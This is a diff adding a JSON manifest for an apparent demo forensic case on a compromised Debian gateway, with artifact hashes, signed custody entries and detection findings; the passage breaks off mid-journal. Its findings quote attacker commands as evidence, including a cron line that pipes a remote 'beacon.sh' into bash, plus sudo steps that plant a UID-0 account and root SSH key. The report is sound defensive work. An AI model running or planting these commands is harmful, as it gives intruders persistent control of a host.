@@ -1,0 +1,659 @@
+{
+  "integrity": {
+    "algorithm": "Ed25519+SHA-256",
+    "key_id": "7501c6d74ec9689a",
+    "manifest_sha256": "f0df90a75c6fae527630824d6d875f1558e0ae7a67a0c30cd55f0dd0d954dd38",
+    "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+    "signature_hex": "55916a5cfb24f8934875458571c51c17982e1733562b14342e14950419333e2394ce6d369df31452b82c36d2f9ce57ce9e2902e04a55ccc0592ccf47cd915b03"
+  },
+  "manifest": {
+    "artifacts": [
+      {
+        "acquisition_mode": "offline",
+        "artifact_id": "ART-disk-image-offline-passwd-accounts",
+        "blake2b": "56ae4054840d6a9ef572c4b4ce2b269a438e2e3c39ebf5a3cdfefe544632b721",
+        "collected_at": "2026-11-15T17:38:31.820526Z",
+        "playbook_id": "disk-image-offline",
+        "sha256": "aa2bc929a7b7f45a811b887f0fc6beee04776ce3eb5fabdd1815177a7a6db034",
+        "size_bytes": 258,
+        "source_origin": "offline:/etc/passwd",
+        "step_id": "passwd-accounts",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\offline\\disk-image-offline\\passwd-accounts.txt"
+      },
+      {
+        "acquisition_mode": "offline",
+        "artifact_id": "ART-disk-image-offline-auth-log",
+        "blake2b": "a201d187e0e66c73bbd3b5d91cb62378174398c0bbfd687770973acb0614d328",
+        "collected_at": "2026-11-15T17:38:31.826476Z",
+        "playbook_id": "disk-image-offline",
+        "sha256": "e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac",
+        "size_bytes": 1020,
+        "source_origin": "offline:/var/log/auth.log",
+        "step_id": "auth-log",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\offline\\disk-image-offline\\auth-log.txt"
+      },
+      {
+        "acquisition_mode": "offline",
+        "artifact_id": "ART-disk-image-offline-cron-persistence",
+        "blake2b": "9f94301f043054bf65266994006ac841a840cd2a380eeacc30adac5f78a4a1fc",
+        "collected_at": "2026-11-15T17:38:31.842002Z",
+        "playbook_id": "disk-image-offline",
+        "sha256": "5354dee235355ecf046fda31db9ebebdf51518ac4360b46effecdbdb81f9cc6c",
+        "size_bytes": 272,
+        "source_origin": "offline:/etc/crontab",
+        "step_id": "cron-persistence",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\offline\\disk-image-offline\\cron-persistence.txt"
+      },
+      {
+        "acquisition_mode": "offline",
+        "artifact_id": "ART-disk-image-offline-root-ssh-keys",
+        "blake2b": "5e84349ef04383a51dafc4f3f69e562942dd45b4fb6e27906078fc3efcdd7835",
+        "collected_at": "2026-11-15T17:38:31.845996Z",
+        "playbook_id": "disk-image-offline",
+        "sha256": "193169bae5ecd179161bd6bbd6c0b66d71791ca0a221ca4198f9ff72355dfae4",
+        "size_bytes": 132,
+        "source_origin": "offline:/root/.ssh/authorized_keys",
+        "step_id": "root-ssh-keys",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\offline\\disk-image-offline\\root-ssh-keys.txt"
+      },
+      {
+        "acquisition_mode": "offline",
+        "artifact_id": "ART-disk-image-offline-root-bash-history",
+        "blake2b": "31f8e953d1214f046e715dcd9ceb0c0f832095452c931fcf4b0e7e16d52770df",
+        "collected_at": "2026-11-15T17:38:31.849555Z",
+        "playbook_id": "disk-image-offline",
+        "sha256": "fc65324609f1b0781d2f06d7290c5777d55be746cf481b1cbad74b7500155912",
+        "size_bytes": 233,
+        "source_origin": "offline:/root/.bash_history",
+        "step_id": "root-bash-history",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\offline\\disk-image-offline\\root-bash-history.txt"
+      },
+      {
+        "acquisition_mode": "live",
+        "artifact_id": "ART-linux-compromise-live-running-processes",
+        "blake2b": "dc2eeb7b2dec8cbf8e4d912e056145b5df8f8443d39816f15fb3e0b04d974936",
+        "collected_at": "2026-11-15T17:38:31.864763Z",
+        "playbook_id": "linux-compromise-live",
+        "sha256": "076fe4952289e8abfab1d825cf34232df1a22d841f0f964bf5adb1af882ad485",
+        "size_bytes": 106,
+        "source_origin": "live_ssh://root@10.0.2.15:22/live_processes",
+        "step_id": "running-processes",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\live\\linux-compromise-live\\running-processes.txt"
+      },
+      {
+        "acquisition_mode": "live",
+        "artifact_id": "ART-linux-compromise-live-logged-in-users",
+        "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+        "collected_at": "2026-11-15T17:38:31.867652Z",
+        "playbook_id": "linux-compromise-live",
+        "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+        "size_bytes": 0,
+        "source_origin": "live_ssh://root@10.0.2.15:22/live_logged_in_users",
+        "step_id": "logged-in-users",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\live\\linux-compromise-live\\logged-in-users.txt"
+      },
+      {
+        "acquisition_mode": "live",
+        "artifact_id": "ART-linux-compromise-live-network-sockets",
+        "blake2b": "ca3dac7716d8f4332096a24c7401a3187a5e6317165a9380b7408671d57c86ba",
+        "collected_at": "2026-11-15T17:38:31.867652Z",
+        "playbook_id": "linux-compromise-live",
+        "sha256": "24c46e98d0380a12ddde8d4cf052677e0eff24f2c24e0228d1b70e9a0d98c30e",
+        "size_bytes": 63,
+        "source_origin": "live_ssh://root@10.0.2.15:22/live_network_sockets",
+        "step_id": "network-sockets",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\live\\linux-compromise-live\\network-sockets.txt"
+      },
+      {
+        "acquisition_mode": "live",
+        "artifact_id": "ART-linux-compromise-live-live-auth-log",
+        "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+        "collected_at": "2026-11-15T17:38:31.868702Z",
+        "playbook_id": "linux-compromise-live",
+        "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+        "size_bytes": 0,
+        "source_origin": "live_ssh://root@10.0.2.15:22/live_auth_log",
+        "step_id": "live-auth-log",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\live\\linux-compromise-live\\live-auth-log.txt"
+      },
+      {
+        "acquisition_mode": "live",
+        "artifact_id": "ART-linux-compromise-live-live-cron",
+        "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+        "collected_at": "2026-11-15T17:38:31.869788Z",
+        "playbook_id": "linux-compromise-live",
+        "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+        "size_bytes": 0,
+        "source_origin": "live_ssh://root@10.0.2.15:22/live_cron",
+        "step_id": "live-cron",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\live\\linux-compromise-live\\live-cron.txt"
+      },
+      {
+        "acquisition_mode": "live",
+        "artifact_id": "ART-linux-compromise-live-live-ssh-keys",
+        "blake2b": "0e5751c026e543b2e8ab2eb06099daa1d1e5df47778f7787faab45cdf12fe3a8",
+        "collected_at": "2026-11-15T17:38:31.869788Z",
+        "playbook_id": "linux-compromise-live",
+        "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+        "size_bytes": 0,
+        "source_origin": "live_ssh://root@10.0.2.15:22/live_ssh_keys",
+        "step_id": "live-ssh-keys",
+        "stored_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\artifacts\\live\\linux-compromise-live\\live-ssh-keys.txt"
+      }
+    ],
+    "case": {
+      "case_id": "CASE-2026-CLO2-DEMO",
+      "created_at": "2026-11-15T17:38:31.689485Z",
+      "description": "",
+      "examiner": "Abdul Haadi",
+      "key_id": "7501c6d74ec9689a",
+      "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+      "title": "Compromised Debian Gateway (prod-gateway-01)"
+    },
+    "correlation_findings": [
+      {
+        "acquisition_modes": "offline",
+        "artifact_ids_json": "[\"ART-disk-image-offline-auth-log\"]",
+        "event_ids_json": "[\"EVT-27664b72d5bc\",\"EVT-868e9eee7d71\",\"EVT-bed08cef6c3b\",\"EVT-96a6f6bc7df7\",\"EVT-520e37b2b431\"]",
+        "finding_id": "FND-VESTARA-RULE-001-7591bc2eea",
+        "first_seen": "2026-04-15T08:10:02Z",
+        "last_seen": "2026-04-15T08:10:16Z",
+        "mitre_tactic": "Initial Access / Credential Access (TA0001 / TA0006)",
+        "mitre_technique": "T1110.001 (Password Guessing) -> T1078 (Valid Accounts)",
+        "provenance_json": "[{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-auth-log\",\"artifact_sha256\":\"e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac\"}]",
+        "rationale": "Source IP 198.51.100.77 generated 4 failed SSH login attempts before successfully authenticating as 'sysadmin'.",
+        "rule_id": "VESTARA-RULE-001",
+        "severity": "HIGH",
+        "title": "SSH Brute-Force Followed by Successful Compromise"
+      },
+      {
+        "acquisition_modes": "live,offline",
+        "artifact_ids_json": "[\"ART-disk-image-offline-auth-log\",\"ART-disk-image-offline-cron-persistence\",\"ART-disk-image-offline-passwd-accounts\",\"ART-disk-image-offline-root-bash-history\",\"ART-disk-image-offline-root-ssh-keys\",\"ART-linux-compromise-live-network-sockets\",\"ART-linux-compromise-live-running-processes\"]",
+        "event_ids_json": "[\"EVT-27664b72d5bc\",\"EVT-868e9eee7d71\",\"EVT-bed08cef6c3b\",\"EVT-96a6f6bc7df7\",\"EVT-520e37b2b431\",\"EVT-cc96b6b4fb3b\",\"EVT-e260270fe5ef\",\"EVT-ba5f90733072\",\"EVT-f0b47b3ad5bb\",\"EVT-76cc9b69095f\",\"EVT-862e019e8776\",\"EVT-32731293cc04\",\"EVT-79e77f6c2091\",\"EVT-9ab51022815b\",\"EVT-b8cd0d1bdc60\",\"EVT-8a45c7004f25\",\"EVT-b9f024f9c0b4\"]",
+        "finding_id": "FND-VESTARA-RULE-008-acb54dae4e",
+        "first_seen": "2026-04-15T08:10:02Z",
+        "last_seen": "2026-11-15T17:38:31.867652Z",
+        "mitre_tactic": "Multi-Stage Kill Chain (TA0001 -> TA0004 -> TA0003)",
+        "mitre_technique": "T1110 -> T1548.003 -> T1053.003 / T1098.004 / T1136.001",
+        "provenance_json": "[{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-auth-log\",\"artifact_sha256\":\"e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac\"},{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-passwd-accounts\",\"artifact_sha256\":\"aa2bc929a7b7f45a811b887f0fc6beee04776ce3eb5fabdd1815177a7a6db034\"},{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-cron-persistence\",\"artifact_sha256\":\"5354dee235355ecf046fda31db9ebebdf51518ac4360b46effecdbdb81f9cc6c\"},{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-root-ssh-keys\",\"artifact_sha256\":\"193169bae5ecd179161bd6bbd6c0b66d71791ca0a221ca4198f9ff72355dfae4\"},{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-root-bash-history\",\"artifact_sha256\":\"fc65324609f1b0781d2f06d7290c5777d55be746cf481b1cbad74b7500155912\"},{\"acquisition_mode\":\"live\",\"artifact_id\":\"ART-linux-compromise-live-running-processes\",\"artifact_sha256\":\"076fe4952289e8abfab1d825cf34232df1a22d841f0f964bf5adb1af882ad485\"},{\"acquisition_mode\":\"live\",\"artifact_id\":\"ART-linux-compromise-live-network-sockets\",\"artifact_sha256\":\"24c46e98d0380a12ddde8d4cf052677e0eff24f2c24e0228d1b70e9a0d98c30e\"}]",
+        "rationale": "Correlated 7 distinct attack stages (VESTARA-RULE-001, VESTARA-RULE-002, VESTARA-RULE-003, VESTARA-RULE-004, VESTARA-RULE-005, VESTARA-RULE-006, VESTARA-RULE-007) across 7 verified forensic artefacts.",
+        "rule_id": "VESTARA-RULE-008",
+        "severity": "CRITICAL",
+        "title": "Multi-Stage Linux Intrusion Chain (Access -> Escalation -> Persistence)"
+      },
+      {
+        "acquisition_modes": "offline",
+        "artifact_ids_json": "[\"ART-disk-image-offline-auth-log\"]",
+        "event_ids_json": "[\"EVT-cc96b6b4fb3b\",\"EVT-e260270fe5ef\",\"EVT-ba5f90733072\"]",
+        "finding_id": "FND-VESTARA-RULE-002-ec764812fb",
+        "first_seen": "2026-04-15T08:11:04Z",
+        "last_seen": "2026-04-15T08:12:19Z",
+        "mitre_tactic": "Privilege Escalation (TA0004)",
+        "mitre_technique": "T1548.003 (Abuse Elevation Control Mechanism: Sudo)",
+        "provenance_json": "[{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-auth-log\",\"artifact_sha256\":\"e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac\"}]",
+        "rationale": "Detected 3 sudo command(s) touching sensitive persistence or privilege paths: /usr/bin/tee -a /etc/passwd; /usr/bin/cp /tmp/.key /root/.ssh/authorized_keys; /usr/bin/tee /etc/cron.d/sys-healthcheck",
+        "rule_id": "VESTARA-RULE-002",
+        "severity": "HIGH",
+        "title": "Suspicious Sudo Privilege Escalation"
+      },
+      {
+        "acquisition_modes": "offline",
+        "artifact_ids_json": "[\"ART-disk-image-offline-passwd-accounts\"]",
+        "event_ids_json": "[\"EVT-f0b47b3ad5bb\"]",
+        "finding_id": "FND-VESTARA-RULE-003-2b061b4775",
+        "first_seen": "2026-11-15T17:38:31.820526Z",
+        "last_seen": "2026-11-15T17:38:31.820526Z",
+        "mitre_tactic": "Persistence / Privilege Escalation (TA0003 / TA0004)",
+        "mitre_technique": "T1136.001 (Create Account: Local Account)",
+        "provenance_json": "[{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-passwd-accounts\",\"artifact_sha256\":\"aa2bc929a7b7f45a811b887f0fc6beee04776ce3eb5fabdd1815177a7a6db034\"}]",
+        "rationale": "Non-root account(s) configured with UID 0 (root privileges) in /etc/passwd: svcbackup",
+        "rule_id": "VESTARA-RULE-003",
+        "severity": "CRITICAL",
+        "title": "Unauthorized UID-0 Backdoor Account"
+      },
+      {
+        "acquisition_modes": "offline",
+        "artifact_ids_json": "[\"ART-disk-image-offline-cron-persistence\"]",
+        "event_ids_json": "[\"EVT-76cc9b69095f\",\"EVT-862e019e8776\"]",
+        "finding_id": "FND-VESTARA-RULE-004-adc316fe6e",
+        "first_seen": "2026-11-15T17:38:31.842002Z",
+        "last_seen": "2026-11-15T17:38:31.842002Z",
+        "mitre_tactic": "Persistence / Execution (TA0003 / TA0002)",
+        "mitre_technique": "T1053.003 (Scheduled Task/Job: Cron)",
+        "provenance_json": "[{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-cron-persistence\",\"artifact_sha256\":\"5354dee235355ecf046fda31db9ebebdf51518ac4360b46effecdbdb81f9cc6c\"}]",
+        "rationale": "Detected 2 cron persistence entry/entries with suspicious indicators: 17 * * * * root cd / && run-parts --report /etc/cron.hourly; */5 * * * * root /bin/bash -c 'curl -fsSL http://198.51.100.77:8080/beacon.sh | /bin/bash'",
+        "rule_id": "VESTARA-RULE-004",
+        "severity": "CRITICAL",
+        "title": "Suspicious Cron Scheduled Task Persistence"
+      },
+      {
+        "acquisition_modes": "offline",
+        "artifact_ids_json": "[\"ART-disk-image-offline-root-ssh-keys\"]",
+        "event_ids_json": "[\"EVT-32731293cc04\"]",
+        "finding_id": "FND-VESTARA-RULE-005-bb920f010a",
+        "first_seen": "2026-11-15T17:38:31.845996Z",
+        "last_seen": "2026-11-15T17:38:31.845996Z",
+        "mitre_tactic": "Persistence (TA0003)",
+        "mitre_technique": "T1098.004 (Account Manipulation: SSH Authorized Keys)",
+        "provenance_json": "[{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-root-ssh-keys\",\"artifact_sha256\":\"193169bae5ecd179161bd6bbd6c0b66d71791ca0a221ca4198f9ff72355dfae4\"}]",
+        "rationale": "Detected 1 SSH public key entry/entries in root-ssh-keys.",
+        "rule_id": "VESTARA-RULE-005",
+        "severity": "HIGH",
+        "title": "SSH Authorized Keys Persistence Entry"
+      },
+      {
+        "acquisition_modes": "offline",
+        "artifact_ids_json": "[\"ART-disk-image-offline-root-bash-history\"]",
+        "event_ids_json": "[\"EVT-79e77f6c2091\",\"EVT-9ab51022815b\",\"EVT-b8cd0d1bdc60\"]",
+        "finding_id": "FND-VESTARA-RULE-006-3b940f8959",
+        "first_seen": "2026-11-15T17:38:31.849555Z",
+        "last_seen": "2026-11-15T17:38:31.849555Z",
+        "mitre_tactic": "Execution / Defense Evasion (TA0002 / TA0005)",
+        "mitre_technique": "T1059.004 (Command and Scripting Interpreter: Unix Shell)",
+        "provenance_json": "[{\"acquisition_mode\":\"offline\",\"artifact_id\":\"ART-disk-image-offline-root-bash-history\",\"artifact_sha256\":\"fc65324609f1b0781d2f06d7290c5777d55be746cf481b1cbad74b7500155912\"}]",
+        "rationale": "Detected 3 post-exploitation command(s) in user shell history.",
+        "rule_id": "VESTARA-RULE-006",
+        "severity": "HIGH",
+        "title": "Post-Exploitation Commands in Shell History"
+      },
+      {
+        "acquisition_modes": "live",
+        "artifact_ids_json": "[\"ART-linux-compromise-live-network-sockets\",\"ART-linux-compromise-live-running-processes\"]",
+        "event_ids_json": "[\"EVT-8a45c7004f25\",\"EVT-b9f024f9c0b4\"]",
+        "finding_id": "FND-VESTARA-RULE-007-8d9e9d0974",
+        "first_seen": "2026-11-15T17:38:31.864763Z",
+        "last_seen": "2026-11-15T17:38:31.867652Z",
+        "mitre_tactic": "Command and Control / Execution (TA0011 / TA0002)",
+        "mitre_technique": "T1071 (Application Layer Protocol) / T1059.004 (Unix Shell)",
+        "provenance_json": "[{\"acquisition_mode\":\"live\",\"artifact_id\":\"ART-linux-compromise-live-running-processes\",\"artifact_sha256\":\"076fe4952289e8abfab1d825cf34232df1a22d841f0f964bf5adb1af882ad485\"},{\"acquisition_mode\":\"live\",\"artifact_id\":\"ART-linux-compromise-live-network-sockets\",\"artifact_sha256\":\"24c46e98d0380a12ddde8d4cf052677e0eff24f2c24e0228d1b70e9a0d98c30e\"}]",
+        "rationale": "Live-host SSH triage captured 2 active suspicious process/socket indicator(s).",
+        "rule_id": "VESTARA-RULE-007",
+        "severity": "CRITICAL",
+        "title": "Volatile Live Process or Network Backdoor Activity"
+      }
+    ],
+    "custody_checkpoints": [
+      {
+        "checkpoint_id": 1,
+        "entry_hash": "d65615f9a84b06ef41bbf51b88f263a2ff757af17f6d320c82d0344e46e69a5a",
+        "key_id": "7501c6d74ec9689a",
+        "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+        "signature_hex": "5818a8cb969d8e44e616b0b3e48d9ceae51fbb4269a2ac055d225a943ed586fa51d3bac1b7474af1fc158cd7675a72249a0ca4092d85de3f15e253cf9bec3b0b",
+        "timestamp": "2026-11-15T17:38:31.689485Z",
+        "up_to_seq": 1
+      },
+      {
+        "checkpoint_id": 2,
+        "entry_hash": "adb6a9171055850934e140ccdbd118710f0cc43bf33ddb6f9b9ce98c2a105cc4",
+        "key_id": "7501c6d74ec9689a",
+        "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+        "signature_hex": "859a53c58c72c56098711f333841385552de3b1d381fe5c65dbc70c1763471842ada904df9f11261a0fce791c4cbaf705f1eb898e3b1db60c805d8cc1abe3202",
+        "timestamp": "2026-11-15T17:38:31.757414Z",
+        "up_to_seq": 2
+      },
+      {
+        "checkpoint_id": 3,
+        "entry_hash": "188da911d5483b868d173ada0aa1147f4d7e51648dafb9b6e3ec5dcd6015f434",
+        "key_id": "7501c6d74ec9689a",
+        "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+        "signature_hex": "b8322ad32f7a1e04620b7843a9ab6759b5119924b142c90c2ec2ad228916a621a19657fe393dcedd7736cdcc0a9dc8ec44cd922aebc27a746365558b0cbb060a",
+        "timestamp": "2026-11-15T17:38:31.796573Z",
+        "up_to_seq": 3
+      },
+      {
+        "checkpoint_id": 4,
+        "entry_hash": "cef71b397ea9a713e7b2f432a5a3738936ae713f80086120a9ae2fd8aab46f4d",
+        "key_id": "7501c6d74ec9689a",
+        "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+        "signature_hex": "a0102a39fcd8a129febada758b7a342e27d69eff7407786ce5b12fac93e598430b867ced8d328d0dc3176e0e055be6ea831822076766d331395be984f4c33107",
+        "timestamp": "2026-11-15T17:38:31.851546Z",
+        "up_to_seq": 8
+      },
+      {
+        "checkpoint_id": 5,
+        "entry_hash": "cfed4e5272c2882c4d32b7c18d1dca7714523ddcc65e79b31e9e691d3e6cd4ed",
+        "key_id": "7501c6d74ec9689a",
+        "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+        "signature_hex": "03a9567b49fcc8edc46bf79cc65b4619a86272f80f7546ab05e8d816fbc03950eeab2e11e768ff4f220b1f7c63f89e1ab8bb9d20ef379fd1128c845626ec040d",
+        "timestamp": "2026-11-15T17:38:31.869788Z",
+        "up_to_seq": 14
+      },
+      {
+        "checkpoint_id": 6,
+        "entry_hash": "05a0a95d543a03460727caff8922eb322f95adb240d7eaa845afb97cbbfa14d1",
+        "key_id": "7501c6d74ec9689a",
+        "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+        "signature_hex": "131bd6d5f850a1b79ceb12a343e2492ead62d4f998926c1eea09e2a42648c802ab8bc10cae44dc008fb61a827e03cdf6e868038d71aafd7765a0fb2f62447f0a",
+        "timestamp": "2026-11-15T17:38:31.957513Z",
+        "up_to_seq": 15
+      },
+      {
+        "checkpoint_id": 7,
+        "entry_hash": "77ea62400a54f29462f433e27c27e04ae87726968af22661419ff4fa69d69ba0",
+        "key_id": "7501c6d74ec9689a",
+        "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+        "signature_hex": "358f25f7a132d42be76c554ac2a37ce9a119bdd8af77408ce04cfaf7dfd2e3c57bc5a7a2a43f084f2ce0611c6b1707837c6c31024f1476911c3ca9ff43d7c002",
+        "timestamp": "2026-11-15T17:38:31.973265Z",
+        "up_to_seq": 16
+      }
+    ],
+    "custody_journal": [
+      {
+        "action": "CASE_INIT",
+        "actor": "Abdul Haadi",
+        "details": {
+          "case_id": "CASE-2026-CLO2-DEMO",
+          "key_id": "7501c6d74ec9689a",
+          "public_key_hex": "61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74",
+          "title": "Compromised Debian Gateway (prod-gateway-01)"
+        },
+        "entry_hash": "d65615f9a84b06ef41bbf51b88f263a2ff757af17f6d320c82d0344e46e69a5a",
+        "evidence_id": null,
+        "prev_hash": "0000000000000000000000000000000000000000000000000000000000000000",
+        "seq": 1,
+        "timestamp": "2026-11-15T17:38:31.689485Z"
+      },
+      {
+        "action": "EVIDENCE_ACQUIRED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "offline",
+          "blake2b": "c71a3de975d8eff0baea1a85506829dfa15724a59a5fd0f78ebb97df4fda4ee9",
+          "image_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\evidence\\EV-DISK-001.raw",
+          "label": "Gateway Root Disk Image",
+          "protection_state": "FILE_IMAGE_SOURCE",
+          "sha256": "6b816509e8a8db5a844dba9f6897dd3f9c4f59dcc64e034d4538696e1c76d6ba",
+          "size_bytes": 33792,
+          "source_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\suspect-disk.img"
+        },
+        "entry_hash": "adb6a9171055850934e140ccdbd118710f0cc43bf33ddb6f9b9ce98c2a105cc4",
+        "evidence_id": "EV-DISK-001",
+        "prev_hash": "d65615f9a84b06ef41bbf51b88f263a2ff757af17f6d320c82d0344e46e69a5a",
+        "seq": 2,
+        "timestamp": "2026-11-15T17:38:31.757414Z"
+      },
+      {
+        "action": "EVIDENCE_VERIFY_PASS",
+        "actor": "Abdul Haadi",
+        "details": {
+          "actual_blake2b": "c71a3de975d8eff0baea1a85506829dfa15724a59a5fd0f78ebb97df4fda4ee9",
+          "actual_sha256": "6b816509e8a8db5a844dba9f6897dd3f9c4f59dcc64e034d4538696e1c76d6ba",
+          "actual_size_bytes": 33792,
+          "checked_path": "C:\\Users\\Lenovo\\AppData\\Local\\Temp\\vestara-demo-case-a80bj7qu\\ws\\evidence\\EV-DISK-001.raw",
+          "expected_blake2b": "c71a3de975d8eff0baea1a85506829dfa15724a59a5fd0f78ebb97df4fda4ee9",
+          "expected_sha256": "6b816509e8a8db5a844dba9f6897dd3f9c4f59dcc64e034d4538696e1c76d6ba",
+          "expected_size_bytes": 33792,
+          "mismatches": [],
+          "passed": true
+        },
+        "entry_hash": "188da911d5483b868d173ada0aa1147f4d7e51648dafb9b6e3ec5dcd6015f434",
+        "evidence_id": "EV-DISK-001",
+        "prev_hash": "adb6a9171055850934e140ccdbd118710f0cc43bf33ddb6f9b9ce98c2a105cc4",
+        "seq": 3,
+        "timestamp": "2026-11-15T17:38:31.796573Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "offline",
+          "artifact_id": "ART-disk-image-offline-passwd-accounts",
+          "blake2b": "56ae4054840d6a9ef572c4b4ce2b269a438e2e3c39ebf5a3cdfefe544632b721",
+          "playbook_id": "disk-image-offline",
+          "sha256": "aa2bc929a7b7f45a811b887f0fc6beee04776ce3eb5fabdd1815177a7a6db034",
+          "size_bytes": 258,
+          "source_origin": "offline:/etc/passwd",
+          "step_id": "passwd-accounts"
+        },
+        "entry_hash": "b87cd83ee1236ba739ca21d2d16b284df590836fe488751833bb4286882e819e",
+        "evidence_id": null,
+        "prev_hash": "188da911d5483b868d173ada0aa1147f4d7e51648dafb9b6e3ec5dcd6015f434",
+        "seq": 4,
+        "timestamp": "2026-11-15T17:38:31.820526Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "offline",
+          "artifact_id": "ART-disk-image-offline-auth-log",
+          "blake2b": "a201d187e0e66c73bbd3b5d91cb62378174398c0bbfd687770973acb0614d328",
+          "playbook_id": "disk-image-offline",
+          "sha256": "e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac",
+          "size_bytes": 1020,
+          "source_origin": "offline:/var/log/auth.log",
+          "step_id": "auth-log"
+        },
+        "entry_hash": "03441a0f8a0fa707600b6ffbc930cc434123f90b14c57ea1dfb1240f49075121",
+        "evidence_id": null,
+        "prev_hash": "b87cd83ee1236ba739ca21d2d16b284df590836fe488751833bb4286882e819e",
+        "seq": 5,
+        "timestamp": "2026-11-15T17:38:31.826476Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "offline",
+          "artifact_id": "ART-disk-image-offline-cron-persistence",
+          "blake2b": "9f94301f043054bf65266994006ac841a840cd2a380eeacc30adac5f78a4a1fc",
+          "playbook_id": "disk-image-offline",
+          "sha256": "5354dee235355ecf046fda31db9ebebdf51518ac4360b46effecdbdb81f9cc6c",
+          "size_bytes": 272,
+          "source_origin": "offline:/etc/crontab",
+          "step_id": "cron-persistence"
+        },
+        "entry_hash": "fad8e537e60cec79718756a9cafa8929c3c0cc3648ddc8287ede77960594da0f",
+        "evidence_id": null,
+        "prev_hash": "03441a0f8a0fa707600b6ffbc930cc434123f90b14c57ea1dfb1240f49075121",
+        "seq": 6,
+        "timestamp": "2026-11-15T17:38:31.842002Z"
+      },
+      {
+        "action": "ARTIFACT_COLLECTED",
+        "actor": "Abdul Haadi",
+        "details": {
+          "acquisition_mode": "offline",
+          "artifact_id": "ART-disk-image-offline-root-ssh-keys",
+          "blake2b": "5e84349ef04383a51dafc4f3f69e562942dd45b4fb6e27906078fc3efcdd7835",
+          "playbook_id": "disk-image-offline",
+          "sha256": "193169bae5ecd179161bd6bbd6c0b66d71791ca0a221ca4198f9ff72355dfae4",
+          "size_bytes": 132,
+          "source_origin": "offline:/root/.ssh/authorized_keys",
+          "step_id": "root-ssh-keys"
+        },
